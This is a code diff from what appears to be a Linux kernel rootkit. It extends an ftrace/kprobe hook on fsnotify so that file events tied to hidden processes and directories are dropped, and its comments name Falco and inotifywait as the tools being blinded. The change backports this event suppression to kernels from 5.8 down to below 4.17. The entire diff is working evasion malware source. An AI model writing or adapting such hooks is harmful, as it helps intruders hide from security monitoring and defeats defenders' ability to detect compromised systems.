@@ -1,10 +1,3 @@
-#include <linux/version.h>
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,9,0)
-/* fsnotify 5th arg is const struct qstr *file_name only since 5.9.
- * On older kernels (5.4, 4.4, 3.10) it was const unsigned char * or
- * the parameter didn't exist — hooking with the wrong signature panics.
- * Guard the entire file; the header provides inline stubs for <5.9. */
-
 #include "../include/core.h"
 #include "../ftrace/hook_helper.h"
 #include "../include/hiding_directory_def.h"
@@ -20,23 +13,17 @@
  * including Falco (fanotify FAN_OPEN_EXEC_PERM) and inotifywait (inotify).
  *
  * fsnotify is NOT a syscall — it uses normal C calling convention.
- * The hook must match the original signature exactly (not pt_regs).
- *
- * Signature (stable from kernel 5.9 through 6.12+):
- *   int fsnotify(__u32 mask, const void *data, int data_type,
- *                struct inode *dir, const struct qstr *file_name,
- *                struct inode *inode, u32 cookie);
+ * The hook must match the original signature exactly (not pt_regs):
+ *   >= 5.9 : (__u32 mask, const void *data, int data_type, struct inode *dir,
+ *             const struct qstr *file_name, struct inode *inode, u32 cookie)
+ *   5.4..5.8: (struct inode *to_tell, __u32 mask, const void *data, int data_is,
+ *             const struct qstr *name, u32 cookie)
+ *   < 5.4  : same 6-arg shape with const unsigned char *name (void *data on
+ *             4.4; const void *data on 3.10/4.17-5.3).
  */
 
-/* data_type constants from include/linux/fsnotify_backend.h (stable 5.9+).
- * Defined locally to avoid pulling in the full fsnotify backend header. */
 #define NCH_FSNOTIFY_EVENT_PATH   1
 #define NCH_FSNOTIFY_EVENT_INODE  2
-
-static int (*orig_fsnotify)(__u32, const void *, int,
-                            struct inode *, const struct qstr *,
-                            struct inode *, u32);
-
 
 /*
  * Check a kernel-space dentry/file name against suppression criteria.
@@ -72,6 +59,13 @@ static notrace bool notify_name_hidden(const char *name)
 
     return is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid);
 }
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,9,0)
+
+static int (*orig_fsnotify)(__u32, const void *, int,
+                            struct inode *, const struct qstr *,
+                            struct inode *, u32);
+
 static notrace int hook_fsnotify(__u32 mask, const void *data, int data_type,
                                  struct inode *dir,
                                  const struct qstr *file_name,
@@ -106,11 +100,81 @@ static struct ftrace_hook hooks[] = {
     HOOK("fsnotify", hook_fsnotify, &orig_fsnotify),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
 static struct ftrace_hook hooks[0];
 #endif
+
+#else /* < 5.9: old six-argument fsnotify */
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,4,0)
+static int (*orig_fsnotify_old)(struct inode *, __u32, const void *, int,
+                                const struct qstr *, u32);
+
+static notrace int hook_fsnotify_old(struct inode *to_tell, __u32 mask,
+                                     const void *data, int data_is,
+                                     const struct qstr *name, u32 cookie)
+{
+    if (name && notify_name_hidden(name->name))
+        return 0;
+    if (!name && data && data_is == NCH_FSNOTIFY_EVENT_PATH) {
+        const struct path *p = data;
+        if (p->dentry && p->dentry->d_name.name &&
+            notify_name_hidden(p->dentry->d_name.name))
+            return 0;
+    }
+    return orig_fsnotify_old(to_tell, mask, data, data_is, name, cookie);
+}
+#else
+static int (*orig_fsnotify_old)(struct inode *, __u32, const void *, int,
+                                const unsigned char *, u32);
+
+static notrace int hook_fsnotify_old(struct inode *to_tell, __u32 mask,
+                                     const void *data, int data_is,
+                                     const unsigned char *name, u32 cookie)
+{
+    if (name && notify_name_hidden((const char *)name))
+        return 0;
+    if (!name && data && data_is == NCH_FSNOTIFY_EVENT_PATH) {
+        const struct path *p = data;
+        if (p->dentry && p->dentry->d_name.name &&
+            notify_name_hidden(p->dentry->d_name.name))
+            return 0;
+    }
+    return orig_fsnotify_old(to_tell, mask, data, data_is, name, cookie);
+}
+#endif
+
+static struct ftrace_hook hooks[] = {
+    HOOK("fsnotify", hook_fsnotify_old, &orig_fsnotify_old),
+};
+
+#else /* < 4.17: kprobe pre_handler, direct C-ABI registers */
+
+static notrace int hook_fsnotify_kp(struct pt_regs *regs)
+{
+    const char *name = (const char *)regs->r8;
+    const void *data = (const void *)regs->dx;
+    int data_is = (int)regs->cx;
+
+    if (name && notify_name_hidden(name))
+        return NCH_HIDE_ZERO;
+    if (!name && data && data_is == NCH_FSNOTIFY_EVENT_PATH) {
+        const struct path *p = data;
+        if (p->dentry && p->dentry->d_name.name &&
+            notify_name_hidden(p->dentry->d_name.name))
+            return NCH_HIDE_ZERO;
+    }
+    return 0;
+}
+
+static struct ftrace_hook hooks[] = {
+    HOOK("fsnotify", hook_fsnotify_kp, NULL),
+};
+
+#endif
+
+#endif /* < 5.9 */
 
 notrace int hiding_notify_init(void)
 {
@@ -124,5 +188,3 @@ notrace void hiding_notify_exit(void)
 {
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
 }
-
-#endif /* KERNEL_VERSION(5,9,0) */
